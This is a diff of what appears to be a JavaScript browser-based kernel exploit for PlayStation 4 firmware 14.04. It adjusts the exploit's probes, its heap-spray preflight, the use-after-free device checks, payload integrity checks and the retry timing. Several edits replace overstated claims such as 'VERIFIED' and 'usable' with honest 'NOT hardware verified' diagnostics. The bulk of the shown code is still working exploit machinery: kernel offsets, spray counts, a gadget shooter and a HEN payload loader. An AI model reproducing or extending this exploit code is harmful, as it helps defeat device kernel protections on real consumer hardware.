@@ -905,12 +905,12 @@ export function probeAfterglow(ctx) {
     }
     for (let i = 0; i < multiTemps.length; i++) sc(S.close, multiTemps[i]);
   } else {
-    multiOpen = 4; 
+    multiOpen = -1; // 14.04 uses a different path; no open test performed
   }
   out.units = multiOpen;
-  out.unitList = multiOpen >= 3 ? ("base-path x" + multiOpen) : ("only " + multiOpen);
-  out.unitRefused = multiOpen >= 3 ? "-" : ("multi-open failed at " + multiOpen);
-  if (multiOpen < 3) no("only " + multiOpen + " simultaneous dipsw opens (need 3+)");
+  out.unitList = _is1404 ? "not tested (pipe-based path)" : (multiOpen >= 3 ? ("base-path x" + multiOpen) : ("only " + multiOpen));
+  out.unitRefused = _is1404 ? "not applicable" : (multiOpen >= 3 ? "-" : ("multi-open failed at " + multiOpen));
+  if (!_is1404 && multiOpen < 3) no("only " + multiOpen + " simultaneous dipsw opens (need 3+)");
 
   const pin = pinCore();
   out.pin = pin.ok ? ("core " + pin.core + " of [" + pin.allowed + "]") : ("FAILED: " + pin.note);
@@ -973,8 +973,8 @@ export function probeAfterglow(ctx) {
   say("probe pin    " + out.pin);
   say("probe window " + out.window);
   say("probe UDP    " + out.udp + " of " + TUNE.sprays + " needed");
-  say("probe SHOTS  " + out.units + " units, a run needs 3");
-  if (out.ok) say("probe VERDICT usable");
+  say("probe SHOTS  " + (_is1404 ? "not measured on 14.04" : out.units + " units, a run needs 3"));
+  if (out.ok) say("probe VERDICT preflight passed (NOT kernel read/write verification)");
   else for (let i = 0; i < out.reasons.length; i++) say("probe BLOCKED " + out.reasons[i]);
   return out;
 }
@@ -988,7 +988,7 @@ async function attempt(ctx, opts) {
   const is1404 = /PlayStation\s+4[\/ ]14\.04(?![0-9])/i.test(ua);
   _is1404 = is1404; 
   if (is1404) {
-    say("Akatsuki KERNEL PORT v4: FW 14.04 — K offsets + PATCHES + BOOTSTRAP from afterglow-web (VERIFIED), swap_rbp=0x0a81418");
+    say("Akatsuki KERNEL PORT v4: FW 14.04 — experimental offsets/bootstrap; NOT hardware verified");
     Object.assign(K, K_1404);
     BOOTSTRAP = BOOTSTRAP_1404;
   } else if (is1402) {
@@ -1013,7 +1013,9 @@ async function attempt(ctx, opts) {
     return false;
   }
   if (is1404 && !(await bdVerifyHen1404(preflightHen))) {
-    say("[preflight] BLOCKED: 14.04 payload SHA256/size mismatch or WebCrypto unavailable");
+    say("[preflight] HEN1404 actual-size=" + preflightHen.length + " expected-size=515328");
+    say("[preflight] WebCrypto SHA-256 available=" + !!(typeof crypto !== "undefined" && crypto.subtle && crypto.subtle.digest));
+    say("[preflight] BLOCKED: 14.04 payload integrity check failed; no kernel operations performed");
     return false;
   }
   if (preflightHen[0] !== 0xE9) {
@@ -1285,6 +1287,17 @@ async function attempt(ctx, opts) {
     }
   }
   
+
+  // V42: The 14.04 pipe path can arm EVFILT_READ but has not demonstrated
+  // a vulnerable kqfilter/UAF lifetime. An armed event is NOT a kernel leak.
+  // Stop before spray rather than report repeated anchor misses as progress.
+  if (is1404 && !_kqDevice) {
+    say("[V42-BLOCKED] no validated 14.04 UAF device; pipe EVFILT_READ alone is insufficient");
+    say("[V42-DIAG] /dev/dipsw clone refused; no alternative kqfilter device selected");
+    say("[V42-DIAG] anchor=not-attempted (not 'missed'); no spray, no kernel writes");
+    STATE.retry = false;
+    return false;
+  }
 
   const shot = shooter(gad);
   const hostPage = plus(libc, HOST.page), hostFree = plus(libc, HOST.free);
@@ -1859,7 +1872,7 @@ export async function runAfterglow(ctx, opts) {
     if (!STATE.retry) return false;
     if (n === max) { say("gave up after " + n + " attempts"); return false; }
     say("attempt " + n + " fell short -- going again");
-    await new Promise(function (ok) { setTimeout(ok, 400); });
+    await new Promise(function (ok) { setTimeout(ok, 200); });
   }
   return false;
 }
